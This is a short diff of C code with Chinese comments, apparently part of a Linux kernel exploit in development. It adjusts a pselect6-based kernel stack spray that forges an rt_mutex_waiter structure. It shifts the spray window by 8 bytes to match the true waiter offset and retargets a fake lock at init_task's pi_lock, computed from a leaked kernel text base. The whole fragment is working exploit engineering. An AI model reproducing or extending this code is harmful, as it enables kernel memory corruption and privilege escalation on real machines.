@@ -2462,11 +2462,22 @@ static void stamp_waiter(void)
                                                              * ★A472: nfds=128 ⇒ szf=16 ⇒ 仅覆盖 bits+0x00..0x30
                                                              *   = waiter.tree(pc/right/left) + pi_tree(pc/right)
                                                              *   ⇒ task@0x38 / lock@0x40 / prio@0x48 **保留内核原值** */
-        unsigned char *fs = (unsigned char *)calloc(1, szf * 3);
+        unsigned char *_fsraw = (unsigned char *)calloc(1, szf * 3 + 32);   /* ★A528: +32 左移窗口 */
+        unsigned char *fs = _fsraw ? _fsraw + 16 : NULL;
+        /* ★A528: KP1924 证明内核的 rt_mutex_waiter 在 stack_fds+0x00（不是 +0x08），
+         *   本代码所有字段偏移按 waiter=bits+0x08 写死 ⇒ 整体多 8 字节。
+         *   G12_WAITER_REL=0 ⇒ 窗口左移 8 字节，令 fs+0x08 落在 bits+0x00。 */
+        unsigned char *fsp = fs;   /* ★A528b: 传给内核的指针（写字段仍用 fs）
+                                    * 内核从 fsp 起拷贝 ⇒ 字段 fs+X 落在栈上 (X-8) 处 */
+        if (fs && getenv("G12_WAITER_REL") && atol(getenv("G12_WAITER_REL"))==0) fsp = fs + 8;
         uint64_t boff = getenv("G12_BUF_OFF") ? strtoull(getenv("G12_BUF_OFF"), NULL, 0) : 0x3cd8UL;
         uint64_t bits = (uint64_t)g_stack_base + boff;
         uint64_t waiter = bits + 0x08UL;
         uint64_t lk = bits + (getenv("G12_PS_LK_REL") ? strtoull(getenv("G12_PS_LK_REL"), NULL, 0) : 0x50UL);
+        /* ★A529: 假锁改用内核里必然映射的真锁——init_task.pi_lock（init_task+0x8c8）。
+         * 动机：KP1928 里 trylock 对我们按 g_stack_base 算出的地址报"页表未映射"
+         * （FSC=0x06），说明这次泄漏的栈基指向已释放的栈 ⇒ 不能再依赖 g_stack_base 的绝对值。 */
+        if (getenv("G12_PS_LK_INITPI")) lk = (uint64_t)g_text + (uint64_t)OFF_INIT_TASK + 0x8c8ULL;
         /* ★A523: lk=bits+0x10 ⇒ mirror 全字段落在第二块(outp, bits+0x10..0x30)：
          *   wait_lock bits+0x10(fs+0x10=0, 低32=0 ⇒ trylock 必成功, owner字段=0)
          *   rb_root   bits+0x20(0)  leftmost bits+0x28(0)  owner bits+0x30(0)
@@ -2523,7 +2534,7 @@ static void stamp_waiter(void)
         { long rep = getenv("G12_SPRAY_LOOP") ? strtol(getenv("G12_SPRAY_LOOP"), NULL, 0) : 3; long k2;
           for (k2 = 0; k2 < rep; k2++) {
               struct timeval tv0; tv0.tv_sec = 0; tv0.tv_usec = 0;
-              long r = syscall(SYS_pselect6, (int)nfds, fs, fs + szf, fs + 2 * szf, &tv0, (void *)0);
+              long r = syscall(SYS_pselect6, (int)nfds, fsp, fsp + szf, fsp + 2 * szf, &tv0, (void *)0);
               g_stamp_ret = (r < 0) ? -errno : (int)r; g_stamp_errno = errno;
           } }
         g_ps_ret = g_stamp_ret;
